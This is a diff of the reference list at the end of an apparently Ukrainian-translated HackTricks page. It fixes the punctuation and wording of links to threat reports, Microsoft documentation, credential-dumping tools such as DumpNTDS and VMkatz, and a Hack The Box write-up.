+- [10] [Kaspersky Securelist — Armored Likho розширює свій арсенал кібер шпигунських засобів за допомогою набору інструментів Still](https://securelist.com/armored-likho-still-toolkit/121033)
+- [11] [Microsoft Learn — функція CreateFileW і `FILE_FLAG_BACKUP_SEMANTICS`](https://learn.microsoft.com/en-us/windows/win32/api/fileapi/nf-fileapi-createfilew)
+- [12] [Microsoft Learn — режим резервного копіювання Robocopy `/B`](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/robocopy)
+- [13] [Поширені запитання Telegram — завершення активних сеансів](https://telegram.org/faq)
 - [14] [Microsoft Learn: Remote Credential Guard і Restricted Admin](https://learn.microsoft.com/en-us/windows/security/identity-protection/remote-credential-guard)
-- [15] [Microsoft Learn: захист і керування обліковими даними](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/credentials-protection-and-management)
+- [15] [Microsoft Learn: захист облікових даних і керування ними](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/credentials-protection-and-management)
 - [16] [S12 DumpNTDS.cpp](https://github.com/S12cybersecurity/HandleRedirect/blob/main/DumpNTDS/DumpNTDS/DumpNTDS.cpp)
-- [17] [VMkatz - підтримувані вхідні дані та короткий посібник](https://github.com/nikaiw/VMkatz)
-- [18] [0xdf - HTB: Checkpoint](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
+- [17] [VMkatz — підтримувані вхідні дані та короткий посібник](https://github.com/nikaiw/VMkatz)
+- [18] [0xdf — HTB: Checkpoint](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
 {{#include ../../banners/hacktricks-training.md}}
